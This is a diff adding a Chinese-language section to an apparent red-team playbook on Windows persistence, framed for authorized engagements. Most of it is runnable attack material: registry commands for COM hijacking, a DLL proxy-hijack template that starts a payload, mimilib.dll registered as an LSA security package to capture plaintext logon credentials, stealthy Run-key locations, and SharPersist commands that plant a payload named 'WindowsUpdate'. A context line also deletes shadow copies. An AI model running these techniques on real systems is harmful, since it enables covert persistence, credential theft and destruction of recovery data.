@@ -302,6 +302,58 @@ vssadmin delete shadows /for=C: /quiet
 
 清理原则：① 先备份/快照再做破坏性清理；② 删 LSASS dump 与落地的 procdump/mimikatz/SharpHound；③ 撤掉本次建的计划任务/服务/注册表项（各段都有逐字删除命令）；④ 卷影与日志清理属高噪声动作，交付前与客户对齐口径。
 
+### 补充：offensive-persistence 的可执行细节
+
+**COM 劫持（HKCU 覆盖 HKLM，用户登录即由 explorer 拉起，不留二进制在启动项）**
+
+```powershell
+# MMDeviceEnumerator {BCDE0395-E52F-467C-8E3D-C4579291692E}：explorer 会去加载它
+New-Item -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Value "C:\Users\Public\payload.dll" -Force
+New-ItemProperty -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Name "ThreadingModel" -Value "Both" -Force
+```
+
+找候选：HKLM 下存在 `InprocServer32`、HKCU 下**同名 CLSID 不存在**的项——这类才能被你单方面覆盖。
+
+**DLL 搜索顺序劫持的代理模板**（既要转发原函数、又要在加载时装弹）：
+
+```c
+#include <windows.h>
+#pragma comment(linker, "/export:OriginalFunc=legit.OriginalFunc")
+BOOL WINAPI DllMain(HINSTANCE h, DWORD why, LPVOID r) {
+    if (why == DLL_PROCESS_ATTACH) CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)PayloadFunc, NULL, 0, NULL);
+    return TRUE;
+}
+// cl /LD /Fe:target.dll hijack.c
+```
+
+**SSP DLL（重启后仍能抓明文登录凭据）**
+
+```bat
+copy mimilib.dll C:\Windows\System32\
+reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v "Security Packages" /t REG_MULTI_SZ /d "kerberos\0msv1_0\0schannel\0wdigest\0tspkg\0pku2u\0mimilib" /f
+```
+内存版 `misc::memssp` 不落 DLL、但重启失效（且凭据写 `C:\Windows\System32\mimilsa.log`，这条日志本身就是取证点）。
+
+**注册表驻留的其它位置（本卡 §3 六路之外，审计常漏）**：
+
+```text
+HKCU\Software\Microsoft\Windows\CurrentVersion\RunServices
+HKCU\Software\Microsoft\Windows NT\CurrentVersion\Windows\load
+HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run
+HKLM\System\CurrentControlSet\Services\<svc>\ImagePath      （改现成服务，比新建更隐蔽）
+HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell / Userinit
+```
+
+**三件套一次做完（加 / 查 / 删）** 用 SharPersist 省手误：
+
+```bash
+SharPersist.exe -t reg -c "C:\Users\Public\payload.exe" -a "" -k "hkcurun" -v "WindowsUpdate" -m add
+SharPersist.exe -t reg -k "hkcurun" -m list
+SharPersist.exe -t reg -k "hkcurun" -v "WindowsUpdate" -m remove
+```
+
+**验证纪律**：每条通道都要「断掉原入口后的新会话触发」才算成立——`sc qc` 的 `START_TYPE`、`schtasks /query /v` 的 `Last Run Time`、WMI 三件套齐全，三者是你报告里唯一被认的证据；`sc create` 成功但 `sc start` 回 1053 的那条是假阳性，别写进成果。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
